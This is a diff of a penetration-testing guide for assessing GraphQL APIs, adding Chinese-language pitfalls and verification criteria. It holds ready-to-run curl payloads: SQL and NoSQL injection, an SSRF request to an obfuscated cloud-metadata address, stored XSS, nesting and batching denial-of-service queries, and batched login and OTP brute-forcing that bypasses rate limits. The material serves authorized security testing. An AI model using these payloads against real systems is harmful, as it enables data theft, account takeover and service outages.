@@ -1,8 +1,6 @@
 ---
 name: performing-graphql-security-assessment
-description: Assessing GraphQL API endpoints for introspection leaks, injection attacks,
-  authorization flaws, and denial-of-service vulnerabilities during authorized security
-  tests.
+description: GraphQL 端点安全评估：内省泄露/注入/授权缺陷/DoS 系统化检测。
 domain: cybersecurity
 subdomain: web-application-security
 tags:
@@ -15,6 +13,7 @@ tags:
 version: '1.0'
 author: mahipal
 license: Apache-2.0
+platforms: [linux, macos]
 nist_csf:
 - PR.PS-01
 - ID.RA-01
@@ -29,6 +28,9 @@ mitre_attack:
 ---
 
 # Performing GraphQL Security Assessment
+
+> 原始 description（2026-12-16 六段契约迁移压缩至 ≤60 字符，原文保留）：Assessing GraphQL API endpoints for introspection leaks, injection attacks, authorization flaws, and denial-of-service vulnerabilities during authorized security tests.
+
 
 ## When to Use
 
@@ -48,29 +50,41 @@ mitre_attack:
 - **clairvoyance**: GraphQL schema enumeration when introspection is disabled
 - **curl**: For manual GraphQL query submission
 
-## Workflow
+## How to Run
+
+```bash
+TARGET="https://example.com/graphql"   # 已授权目标
+# 1) 发现端点（Procedure Step 1 路径循环 graphql/graphiql/playground/...）
+# 2) 内省最小判别：
+curl --max-time 10 -s -X POST -H "Content-Type: application/json" \
+  -d '{"query":"{ __schema { queryType { name } mutationType { name } } }"}' "$TARGET"
+# 返回 __schema 数据 = 内省开放，进入完整内省与 Voyager 可视化；报错则走 clairvoyance
+# 3) 按 Procedure Step 3-6 测授权、注入、DoS 与批量绕过
+```
+
+## Procedure
 
 ### Step 1: Discover and Fingerprint GraphQL Endpoints
 
 Locate GraphQL endpoints and confirm GraphQL is running.
 
-```bash
 # Common GraphQL endpoint paths
 for path in graphql graphiql playground query gql api/graphql \
   v1/graphql v2/graphql graphql/console; do
-  status=$(curl -s -o /dev/null -w "%{http_code}" \
+  status=$(curl --max-time 10 -s -o /dev/null -w "%{http_code}" \
     -X POST -H "Content-Type: application/json" \
     -d '{"query":"{__typename}"}' \
     "https://target.example.com/$path")
   echo "$path: $status"
+sleep 0.3  # 批量限速（六段契约迁移：批量循环休眠）
 done
 
 # Check for GraphQL IDEs (GraphiQL, Playground)
-curl -s "https://target.example.com/graphiql" | grep -i "graphiql"
-curl -s "https://target.example.com/graphql/playground" | grep -i "playground"
+curl --max-time 10 -s "https://target.example.com/graphiql" | grep -i "graphiql"
+curl --max-time 10 -s "https://target.example.com/graphql/playground" | grep -i "playground"
 
 # Fingerprint GraphQL engine
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '{"query":"{__typename}"}' \
   "https://target.example.com/graphql"
@@ -78,7 +92,6 @@ curl -s -X POST \
 
 # Check for WebSocket GraphQL subscriptions
 # ws://target.example.com/graphql (or wss://)
-```
 
 ### Step 2: Perform Schema Introspection
 
@@ -86,13 +99,13 @@ Extract the full GraphQL schema to understand the API surface.
 
 ```bash
 # Full introspection query
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '{"query":"{ __schema { types { name kind fields { name type { name kind ofType { name kind } } } } mutationType { fields { name } } queryType { fields { name } } subscriptionType { fields { name } } } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # Comprehensive introspection query
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '{"query":"query IntrospectionQuery{__schema{queryType{name}mutationType{name}subscriptionType{name}types{...FullType}directives{name description locations args{...InputValue}}}}fragment FullType on __Type{kind name description fields(includeDeprecated:true){name description args{...InputValue}type{...TypeRef}isDeprecated deprecationReason}inputFields{...InputValue}interfaces{...TypeRef}enumValues(includeDeprecated:true){name description isDeprecated deprecationReason}possibleTypes{...TypeRef}}fragment InputValue on __InputValue{name description type{...TypeRef}defaultValue}fragment TypeRef on __Type{kind name ofType{kind name ofType{kind name ofType{kind name ofType{kind name ofType{kind name ofType{kind name}}}}}}}"}' \
   "https://target.example.com/graphql" | jq . > schema.json
@@ -113,34 +126,34 @@ Verify that access control is enforced at the field and object level.
 
 ```bash
 # Test querying all users (should require admin)
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $USER_TOKEN" \
   -d '{"query":"{ users { id email role passwordHash } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # Test accessing sensitive fields on own user
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $USER_TOKEN" \
   -d '{"query":"{ user(id: 1) { id email ssn creditCard internalNotes } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # Test mutation authorization (admin-only actions with user token)
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $USER_TOKEN" \
   -d '{"query":"mutation { deleteUser(id: 2) { success } }"}' \
   "https://target.example.com/graphql" | jq .
 
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $USER_TOKEN" \
   -d '{"query":"mutation { updateUserRole(userId: 1, role: ADMIN) { id role } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # Test without any authentication
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '{"query":"{ users { id email } }"}' \
   "https://target.example.com/graphql" | jq .
@@ -152,35 +165,35 @@ Assess GraphQL queries for SQL injection, NoSQL injection, and other injection t
 
 ```bash
 # SQL injection in GraphQL arguments
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TOKEN" \
   -d '{"query":"{ user(name: \"admin\\\" OR 1=1--\") { id email } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # NoSQL injection (MongoDB)
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TOKEN" \
   -d '{"query":"{ users(filter: {email: {$ne: \"\"}}) { id email } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # Test for SSRF via GraphQL
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TOKEN" \
-  -d '{"query":"mutation { importData(url: \"http://169.254.169.254/latest/meta-data/\") { result } }"}' \
+  -d '{"query":"mutation { importData(url: \"http://0xa9.0xfe.0xa9.0xfe/latest/meta-data/\") { result } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # Test for stored XSS via mutations
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TOKEN" \
   -d '{"query":"mutation { updateProfile(bio: \"<script>alert(1)</script>\") { id bio } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # GraphQL directive injection
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '{"query":"{ user(id: 1) { email @deprecated } }"}' \
   "https://target.example.com/graphql" | jq .
@@ -192,34 +205,34 @@ Assess query complexity limits and resource consumption controls.
 
 ```bash
 # Deep nesting attack (query depth)
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TOKEN" \
   -d '{"query":"{ users { friends { friends { friends { friends { friends { friends { friends { name } } } } } } } } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # Width attack (requesting many fields)
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TOKEN" \
   -d '{"query":"{ u1: user(id:1){email} u2: user(id:2){email} u3: user(id:3){email} u4: user(id:4){email} u5: user(id:5){email} u6: user(id:6){email} u7: user(id:7){email} u8: user(id:8){email} u9: user(id:9){email} u10: user(id:10){email} }"}' \
   "https://target.example.com/graphql" | jq .
 
 # Batch query attack
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TOKEN" \
   -d '[{"query":"{ user(id:1){email} }"},{"query":"{ user(id:2){email} }"},{"query":"{ user(id:3){email} }"},{"query":"{ user(id:4){email} }"},{"query":"{ user(id:5){email} }"}]' \
   "https://target.example.com/graphql" | jq .
 
 # Fragment-based circular reference
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '{"query":"{ users { ...A } } fragment A on User { friends { ...B } } fragment B on User { friends { ...A } }"}' \
   "https://target.example.com/graphql" | jq .
 
 # Test for unbounded pagination
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TOKEN" \
   -d '{"query":"{ users(first: 1000000) { id email } }"}' \
@@ -232,7 +245,7 @@ Use query batching to brute-force credentials or bypass rate limiting.
 
 ```bash
 # Batch login attempts to bypass rate limiting
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '[
     {"query":"mutation{login(email:\"admin@target.com\",password:\"password1\"){token}}"},
@@ -244,7 +257,7 @@ curl -s -X POST \
   "https://target.example.com/graphql" | jq .
 
 # Batch OTP verification attempts
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '[
     {"query":"mutation{verifyOTP(code:\"000000\"){success}}"},
@@ -256,11 +269,28 @@ curl -s -X POST \
   "https://target.example.com/graphql" | jq .
 
 # Alias-based batching (same operation, different aliases)
-curl -s -X POST \
+curl --max-time 10 -s -X POST \
   -H "Content-Type: application/json" \
   -d '{"query":"mutation { a1:login(email:\"admin@test.com\",password:\"pass1\"){token} a2:login(email:\"admin@test.com\",password:\"pass2\"){token} a3:login(email:\"admin@test.com\",password:\"pass3\"){token} }"}' \
   "https://target.example.com/graphql" | jq .
 ```
+
+## Pitfalls
+
+- `{__typename}` 返回 200 不代表端点就是 GraphQL：部分网关对任意 POST 回 200+errors 结构；判定以响应体含 `data`/GraphQL 风格 `errors` 为准。
+- 内省被禁用 ≠ 无泄露面：clairvoyance 词典盲猜只能恢复常见字段，私有字段漏猜不代表不存在——报告里必须写明方法学局限。
+- 深度/宽度/批量 DoS 测试可能造成真实业务影响：授权范围确认后再测，控制并发与嵌套层数，出现 5xx 立即停止。
+- 批量登录绕过会触发账户锁定与告警：先确认锁定策略，使用测试账户，并与 SOC 约定窗口。
+- Apollo 与 Hasura 等引擎错误格式不同：注入判定的基线必须取自同一端点的正常错误响应，勿跨引擎比较。
+- 同一 query 携带 Cookie 与 Bearer 的结果可能不同：授权测试要覆盖应用实际使用的两种认证通道。
+
+## Verification
+
+- 字段级授权缺失判定：低权 token 查询敏感字段（`passwordHash`/`ssn`/`internalNotes`）时 `data` 含非 null 值——返回 403/errors 不算命中。
+- 内省泄露判定：完整内省响应包含 `__schema.types`，且其中出现未在前端流量出现过的内部类型/变异名（如 `AdminSettings`）。
+- 注入判定：注入参数引发与基线不同的数据库错误消息，或布尔条件造成数据集差异——仅 200 快速返回不算。
+- DoS 判定：深嵌套/大宽度查询返回超时、5xx 或复杂度限制错误（如 `max depth exceeded`）——毫秒级正常返回说明有防护。
+- 批量绕过判定：单 HTTP 请求携带 N 个 login mutation 收到 N 个独立响应，且对比单发触发 429 的基线未被限流。
 
 ## Key Concepts
 
